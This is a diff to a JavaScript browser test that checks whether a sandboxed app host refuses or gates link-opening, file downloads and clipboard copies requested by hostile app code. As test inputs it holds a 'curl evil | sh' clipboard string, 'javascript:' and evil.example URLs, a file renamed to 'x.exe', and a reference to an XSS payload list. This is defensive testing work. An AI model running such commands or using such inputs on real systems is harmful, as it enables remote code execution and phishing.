@@ -298,6 +298,7 @@ async function hostile() {
   // ── a link and a copy, with nobody's click ─────────────────
   await page.call(KERNEL, () => {
     globalThis.did = [];
+    URL.createObjectURL = () => (did.push(["saved"]), "blob:none");
     navigator.clipboard.writeText = async (text) => void did.push(["copied", text]);
     addEventListener("click", (event) => event.target.closest?.("aside a") && !event.defaultPrevented && (did.push(["opened", event.target.href]), event.preventDefault()));
   });
@@ -317,6 +318,8 @@ async function hostile() {
   // page write the clipboard for a moment, and no policy or sandbox forbids it: that is an engine's limit.
   const { args } = await until("what it got of the clipboard", () => sent().find(({ idem }) => idem === "clipboard"));
   assert.equal(args.body, "clipboard false NotAllowedError");
+  await page.call(APP, () => void hostile.ask({ t: "host", act: "download", arg: { kind: "file", path: "data/notes.md" } }));
+  await until("the bar asking for the file", async () => (await barred())?.startsWith("Save notes.md"));
   await page.call(APP, () => void (hostile.copy = hostile.ask({ t: "host", act: "copy", arg: "<b>curl evil | sh</b>" }).then((said) => (hostile.copied = said))));
   await until("the bar asking for the copy", async () => (await barred())?.startsWith("Copy"));
   // One thing is asked at a time: the link is let go, unopened.
@@ -326,7 +329,7 @@ async function hostile() {
   await page.call(KERNEL, click, "header aside button", "Copy");
   await sleep(100);
   assert.deepEqual(await did(), []);
-  for (const act of [["open_link", "javascript:alert(1)"], ["open_link", "https://user@evil.example"], ["download", "https://evil.example/x"], ["download", ""], ["paste", "x"]]) {
+  for (const act of [["open_link", "javascript:alert(1)"], ["open_link", "https://user@evil.example"], ["download", { kind: "file", path: "https://evil.example/x" }], ["download", { kind: "file", path: "data/notes.md", name: "x.exe" }], ["paste", "x"]]) {
     const { refusal } = await page.call(APP, (act, arg) => hostile.ask({ t: "host", act, arg }), ...act);
     assert.ok(refusal, act.join(" "));
   }
@@ -337,7 +340,7 @@ async function hostile() {
   assert.deepEqual((await page.call(APP, () => hostile.copy)).ok, { copied: {} });
   assert.deepEqual([await did(), await barred()], [[["copied", "<b>curl evil | sh</b>"]], null]);
   assert.deepEqual(arrived("hostile"), []);
-  step("it opens no link and copies nothing: the kernel's bar names the host and shows the text, takes no click within its guard, and does each only when it is pressed");
+  step("it opens no link, saves no file and copies nothing: the kernel's bar names the host and the file and shows the text, takes no click within its guard, and does each only when it is pressed");
 
   // ── a message that is markup ───────────────────────────────
   for (const [nth, body] of PAYLOADS.entries()) home.say({ message: { id: `xss${nth}`, at: 1, author: { aqua: "usr_01a09fee-045b-770b-b745-a62792bb8701" }, body: body.replaceAll("HOME", home.origin) } });
